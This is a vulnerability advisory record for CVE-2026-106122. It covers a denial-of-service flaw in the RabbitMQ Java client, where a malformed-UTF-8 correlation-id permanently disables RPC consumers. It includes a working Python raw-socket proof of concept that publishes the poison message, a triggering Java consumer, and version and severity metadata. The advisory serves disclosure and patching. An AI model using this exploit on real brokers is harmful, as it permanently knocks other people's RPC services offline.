@@ -1,0 +1,342 @@
+advisory_id: GHSA-7822-rcf6-97fx
+datasource_id: github_osv/GHSA-7822-rcf6-97fx
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-7822-rcf6-97fx/GHSA-7822-rcf6-97fx.json
+aliases:
+  - CVE-2026-106122
+summary: |
+  RabbitMQ: Malformed UTF-8 in shortstr properties permanently disables RPC consumers
+  ### Summary
+
+  A single AMQP message with malformed UTF-8 in a shortstr property (for example `correlation-id`) can permanently disable a Java client RPC consumer.
+
+  The client decodes malformed bytes into U+FFFD replacement characters. Each of those re-encodes to 3 bytes, so a 255-byte property becomes 765 bytes (over the 255-byte shortstr limit). When the application echoes that value back, as the documented RPC pattern does, the encoder throws an unchecked `IllegalArgumentException`. That kills the consumer loop or tears down the channel.
+
+  The message is never acknowledged, so the broker requeues it and it disables the next consumer that picks it up. Recovery does not help; the service stays down until an operator manually purges the queue.
+
+  In short: the decoder produces values the encoder rejects, and any client permitted to *use* an RPC service can permanently destroy it for everyone.
+
+  ### Details
+
+  `ValueReader.readShortstr` decodes with `new String(b, StandardCharsets.UTF_8)`, which silently substitutes U+FFFD for malformed input:
+
+  https://github.com/rabbitmq/rabbitmq-java-client/blob/main/src/main/java/com/rabbitmq/client/impl/ValueReader.java#L69-L75
+
+  `ValueWriter.writeShortstr` then rejects the result with an unchecked exception:
+
+  https://github.com/rabbitmq/rabbitmq-java-client/blob/main/src/main/java/com/rabbitmq/client/impl/ValueWriter.java#L44-L56
+
+  So a value the library itself produced cannot be passed back to the library. Any shortstr property that arrives from the wire and is echoed back (`correlation-id`, `reply-to` used as a routing key, `message-id`, `type`, `app-id`) is affected.
+
+  Two consumption paths are impacted:
+
+  1. **`RpcServer.mainloop()`** catches only `InterruptedException` and `ShutdownSignalException`, so the exception escapes and the loop thread dies silently:
+     https://github.com/rabbitmq/rabbitmq-java-client/blob/main/src/main/java/com/rabbitmq/client/RpcServer.java#L109-L129
+
+  2. **The pattern in the official tutorial** (`basicConsume` + `DeliverCallback`, echoing `correlationId` and publishing to `replyTo`) throws inside the callback, and the channel is closed by the exception handler. This is the more widely used of the two.
+
+  In both cases `autoAck` is `false` and the ack is never reached, so the message returns to the queue.
+
+  A related instance exists in the library's own recovery path: `RecordedConsumer.recover()` re-sends the broker-assigned consumer tag, which would hit the same throw if a malicious broker assigned a malformed tag.
+
+  ### PoC
+
+  Neither the Java client nor pika can reproduce this: the Java writer rejects oversized strings, and both encode `str` as well-formed UTF-8, which does not expand. The frames must be written by hand. **A triager who tries with a stock client will not reproduce it.**
+
+  1. Start a broker:
+
+  ```bash
+  docker run -it --rm --name rabbitmq -p 5672:5672 rabbitmq
+  ```
+
+  2. Publish a message whose `correlation-id` is 255 × `0xFF`:
+  ```python
+  import socket, struct
+
+  def sstr(b):
+      if isinstance(b, str): b = b.encode()
+      return struct.pack(">B", len(b)) + b
+  def lstr(b): return struct.pack(">I", len(b)) + b
+  def fr(t, ch, p): return struct.pack(">BHI", t, ch, len(p)) + p + b"\xce"
+  def m(c, mi, a=b""): return struct.pack(">HH", c, mi) + a
+
+  QUEUE = "rpc.poison"
+  s = socket.create_connection(("127.0.0.1", 5672), timeout=10)
+
+  def rf():
+      h = b""
+      while len(h) < 7: h += s.recv(7 - len(h))
+      t, ch, sz = struct.unpack(">BHI", h)
+      p = b""
+      while len(p) < sz: p += s.recv(sz - len(p))
+      s.recv(1); return t, ch, p
+  def wait(c, mi):
+      while True:
+          t, ch, p = rf()
+          if t == 1 and struct.unpack(">HH", p[:4]) == (c, mi): return p[4:]
+
+  s.sendall(b"AMQP\x00\x00\x09\x01"); wait(10, 10)
+  s.sendall(fr(1, 0, m(10, 11, struct.pack(">I", 0) + sstr("PLAIN")
+      + lstr(b"\x00guest\x00guest") + sstr("en_US"))))
+  cm, fm, _ = struct.unpack(">HIH", wait(10, 30)[:8])   # must echo broker's limits
+  s.sendall(fr(1, 0, m(10, 31, struct.pack(">H", cm) + struct.pack(">I", fm) + struct.pack(">H", 0))))
+  s.sendall(fr(1, 0, m(10, 40, sstr("/") + sstr("") + b"\x00"))); wait(10, 41)
+  s.sendall(fr(1, 1, m(20, 10, sstr("")))); wait(20, 11)
+  s.sendall(fr(1, 1, m(50, 10, struct.pack(">H", 0) + sstr(QUEUE) + b"\x02"
+      + struct.pack(">I", 0)))); wait(50, 11)
+
+  s.sendall(fr(1, 1, m(60, 40, struct.pack(">H", 0) + sstr("") + sstr(QUEUE) + b"\x00")))
+  props = sstr(b"\xff" * 255) + sstr("some-reply-queue")   # correlation-id = bit 10, reply-to = bit 9
+  s.sendall(fr(2, 1, struct.pack(">HHQ", 60, 0, 6) + struct.pack(">H", (1 << 10) | (1 << 9)) + props))
+  s.sendall(fr(3, 1, b"poison"))
+
+  # close cleanly, otherwise the broker may not commit the publish
+  s.sendall(fr(1, 0, m(10, 50, struct.pack(">H", 200) + sstr("done") + struct.pack(">HH", 0, 0))))
+  wait(10, 51); s.close()
+  print("published to", QUEUE)
+  ```
+
+  3. Run a consumer using the tutorial pattern against `rpc.poison`:
+
+  ```java
+  DeliverCallback cb = (tag, delivery) -> {
+      AMQP.BasicProperties reply = new AMQP.BasicProperties.Builder()
+          .correlationId(delivery.getProperties().getCorrelationId()).build();
+      channel.basicPublish("", delivery.getProperties().getReplyTo(), reply, "pong".getBytes("UTF-8"));
+      channel.basicAck(delivery.getEnvelope().getDeliveryTag(), false);
+  };
+  channel.basicConsume("rpc.poison", false, cb, t -> {});
+  ```
+
+  Observed:
+
+  ```bash
+  java.lang.IllegalArgumentException: Short string too long; utf-8 encoded length = 765, max = 255.
+    at com.rabbitmq.client.impl.ContentHeaderPropertyWriter.writeShortstr(...)
+    at com.rabbitmq.client.impl.ChannelN.basicPublish(ChannelN.java:753)
+  channel open after: false
+  queue depth after: 1
+  ```
+
+  The same message run against `RpcServer.mainloop()` kills the loop thread instead, and re-kills it on every restart.
+
+  **Control:** 255 bytes of valid UTF-8 in the same field is handled normally and acked. The trigger is specifically the malformed input.
+
+  **Negative results, for completeness:** automatic connection recovery does not re-open the channel, so there is no crash loop and no CPU or memory exhaustion. The impact is loss of availability, not resource consumption.
+
+  ### Impact
+  Denial of service against applications that implement AMQP RPC with this client, including the pattern shown in the official Java RPC tutorial.
+impacted_packages:
+  - purl: pkg:maven/com.rabbitmq/amqp-client
+    affected_versions: vers:maven/<=5.35.0
+    fixed_versions: vers:maven/5.36.0
+    affected_packages:
+      - pkg:maven/com.rabbitmq/amqp-client@1.3.0
+      - pkg:maven/com.rabbitmq/amqp-client@1.5.4
+      - pkg:maven/com.rabbitmq/amqp-client@1.5.5
+      - pkg:maven/com.rabbitmq/amqp-client@1.6.0
+      - pkg:maven/com.rabbitmq/amqp-client@1.7.2
+      - pkg:maven/com.rabbitmq/amqp-client@1.8.0
+      - pkg:maven/com.rabbitmq/amqp-client@1.8.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.0.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.1.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.1.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.2.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.3.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.3.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.4.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.5.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.5.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.6.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.6.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.7.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.7.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.0
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.1
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.2
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.3
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.4
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.5
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.6
+      - pkg:maven/com.rabbitmq/amqp-client@2.8.7
+      - pkg:maven/com.rabbitmq/amqp-client@3.0.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.0.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.0.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.0.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.0.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.1.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.1.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.1.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.1.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.1.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.2.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.2.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.2.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.2.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.2.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.3.5
+      - pkg:maven/com.rabbitmq/amqp-client@3.4.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.4.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.4.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.4.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.4.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.5
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.6
+      - pkg:maven/com.rabbitmq/amqp-client@3.5.7
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.0
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.1
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.2
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.3
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.4
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.5
+      - pkg:maven/com.rabbitmq/amqp-client@3.6.6
+      - pkg:maven/com.rabbitmq/amqp-client@4.0.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.0.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.0.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.0.3
+      - pkg:maven/com.rabbitmq/amqp-client@4.1.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.1.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.2.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.2.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.2.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.3.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.4.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.4.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.4.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.5.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.6.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.7.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.8.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.8.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.8.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.8.3
+      - pkg:maven/com.rabbitmq/amqp-client@4.9.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.9.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.9.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.9.3
+      - pkg:maven/com.rabbitmq/amqp-client@4.10.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.11.0
+      - pkg:maven/com.rabbitmq/amqp-client@4.11.1
+      - pkg:maven/com.rabbitmq/amqp-client@4.11.2
+      - pkg:maven/com.rabbitmq/amqp-client@4.11.3
+      - pkg:maven/com.rabbitmq/amqp-client@4.12.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.0.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.1.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.1.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.1.2
+      - pkg:maven/com.rabbitmq/amqp-client@5.2.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.3.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.4.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.4.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.4.2
+      - pkg:maven/com.rabbitmq/amqp-client@5.4.3
+      - pkg:maven/com.rabbitmq/amqp-client@5.5.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.5.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.5.2
+      - pkg:maven/com.rabbitmq/amqp-client@5.5.3
+      - pkg:maven/com.rabbitmq/amqp-client@5.6.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.7.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.7.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.7.2
+      - pkg:maven/com.rabbitmq/amqp-client@5.7.3
+      - pkg:maven/com.rabbitmq/amqp-client@5.8.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.9.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.10.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.11.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.12.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.13.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.13.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.14.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.14.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.14.2
+      - pkg:maven/com.rabbitmq/amqp-client@5.14.3
+      - pkg:maven/com.rabbitmq/amqp-client@5.15.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.16.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.16.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.17.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.17.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.18.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.19.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.20.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.21.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.22.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.23.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.24.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.25.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.26.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.27.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.27.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.28.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.29.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.30.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.31.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.32.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.33.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.33.1
+      - pkg:maven/com.rabbitmq/amqp-client@5.34.0
+      - pkg:maven/com.rabbitmq/amqp-client@5.35.0
+    fixed_packages:
+      - pkg:maven/com.rabbitmq/amqp-client@5.36.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/rabbitmq/rabbitmq-java-client
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/rabbitmq/rabbitmq-java-client
+        commit: b8bd750fa8c90690e859b18d6343b34421309020
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.0'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-7822-rcf6-97fx/GHSA-7822-rcf6-97fx.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-172
+  - CWE-248
+references:
+  - url: https://github.com/rabbitmq/rabbitmq-java-client
+    reference_type:
+    reference_id:
+  - url: https://github.com/rabbitmq/rabbitmq-java-client/pull/2065
+    reference_type: other
+    reference_id: 2065
+  - url: https://github.com/rabbitmq/rabbitmq-java-client/commit/b8bd750fa8c90690e859b18d6343b34421309020
+    reference_type: other
+    reference_id: b8bd750fa8c90690e859b18d6343b34421309020
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-106122
+    reference_type:
+    reference_id: CVE-2026-106122
+  - url: https://github.com/rabbitmq/rabbitmq-java-client/security/advisories/GHSA-7822-rcf6-97fx
+    reference_type: other
+    reference_id: GHSA-7822-rcf6-97fx
+  - url: https://github.com/rabbitmq/rabbitmq-java-client/releases/tag/v5.36.0
+    reference_type: other
+    reference_id: v5.36.0
+exploits: []
+status: Published
+date_published: '2026-10-07 20:25:29+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.4'
+  risk_score: '2.7'
